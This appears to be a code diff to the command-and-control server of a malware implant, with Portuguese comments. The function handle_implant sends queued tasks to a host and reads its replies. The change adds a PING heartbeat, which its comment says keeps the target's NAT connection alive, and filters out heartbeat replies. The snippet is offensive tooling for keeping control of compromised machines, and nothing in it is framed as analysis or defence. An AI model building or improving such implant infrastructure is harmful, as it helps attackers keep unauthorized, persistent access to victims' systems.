@@ -116,14 +116,18 @@ async def handle_implant(reader: asyncio.StreamReader,
                     db.ex("UPDATE tasks SET status='sent' WHERE id=?",
                           (row[0]["id"],))
 
-            # lê resposta/evento (com timeout curto p/ re-checar a fila)
+            # lê resposta/evento com timeout; no timeout manda PING
+            # (heartbeat de aplicação — mantém o NAT do alvo vivo)
             try:
                 frame = await asyncio.wait_for(
-                    _read_frame_async(reader), timeout=5.0)
+                    _read_frame_async(reader), timeout=15.0)
             except asyncio.TimeoutError:
+                await send_frame_async(writer, b"PING")
                 continue
             if frame is None:
                 break
+            if frame[:4] == b"PONG" or frame[:4] == b"ERR|":
+                continue   # reply de heartbeat — não registra
             handle_frame(host_id, frame)
 
     except (asyncio.TimeoutError, ConnectionError, asyncio.IncompleteReadError):
